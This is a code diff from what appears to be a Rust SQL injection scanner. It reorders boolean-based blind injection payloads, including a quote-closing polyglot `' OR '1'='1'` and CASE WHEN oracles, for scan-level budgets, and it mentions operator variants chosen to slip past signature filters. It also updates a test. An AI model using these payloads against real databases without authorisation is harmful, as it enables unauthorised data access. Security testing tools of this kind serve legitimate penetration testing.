@@ -27,11 +27,14 @@ impl BooleanPayload {
 
 /// Generate boolean payloads adapted per DBMS.
 ///
-/// Ordering is load-bearing for `--level` budgets (`payload_budget(level, 2, …)`):
-/// L1 tries the first 2 (polyglot + historical `' OR 1=1`), L2 the first 4,
-/// L3+ the whole list. The five historical payloads keep their relative order
-/// right after the head polyglot so L1/L2 behaviour stays byte-identical when
-/// the polyglot probe is inconclusive.
+/// Ordering is load-bearing for `--level` budgets (`payload_budget(level, 3, …)`
+/// in the boolean scan): L1 tries the first 3 (polyglot + historical
+/// `' OR 1=1` + `' AND 1=1`), L2 the first 6. The AND pair must be inside
+/// the L1 budget: when the baseline value already matches a row
+/// (`id=1` exists), every OR pair is TRUE on both branches and carries no
+/// differential (DVWA `sqli_blind` low, measured miss at L1 and L2).
+/// L3+ the whole list. The historical payloads keep their relative order
+/// right after the head polyglot.
 ///
 /// Every pair is TRUE/FALSE-coherent (same shape, minimal `1`↔`2` / `a`↔`b`
 /// flip) so [`crate::techniques::tamper::tamper_transformation_sets`] can apply
@@ -50,8 +53,7 @@ pub fn boolean_payloads_for(dbms: Option<&str>) -> Vec<BooleanPayload> {
     };
     vec![
         // P0-1 head polyglot (single-quote dominant): closes `'`, `"` and
-        // `()))` in one probe. Double-quote variant sits at index 6 so L1
-        // keeps `[poly, historical ' OR 1=1]` for backward compatibility.
+        // `()))` in one probe. Double-quote variant sits at index 6.
         BooleanPayload::new(
             format!(r#"'"())) OR '1'='1'{comment}"#),
             format!(r#"'"())) OR '1'='2'{comment}"#),
@@ -142,8 +144,8 @@ pub fn boolean_payloads_for(dbms: Option<&str>) -> Vec<BooleanPayload> {
             format!("' OR (CASE WHEN (1=2) THEN 1 ELSE 0 END)=1{comment}"),
             comment,
         ),
-        // Phase 1 P0 operator variants (appended last so L1/L2 budgets stay
-        // byte-identical): RLIKE (LIKE is often signatured), DIV / XOR
+        // Phase 1 P0 operator variants (appended last): RLIKE (LIKE is
+        // often signatured), DIV / XOR
         // arithmetic oracles, and quoteless CHR/CHAR function comparisons.
         // Dialect notes (generic payload list = accepted cost, L1 unchanged):
         // - `RLIKE` is MySQL-only (PG uses `~`, MSSQL `LIKE`); off-DBMS it
@@ -208,7 +210,7 @@ mod tests {
 
     #[test]
     fn head_order_stable_for_level_budgets() {
-        // L1 takes the first 2, L2 the first 4: the head polyglot plus the
+        // L1 takes the first 3, L2 the first 6: the head polyglot plus the
         // historical payloads must keep their relative order.
         let payloads = boolean_payloads_for(None);
         assert!(payloads[0].true_payload.contains("())) OR"));
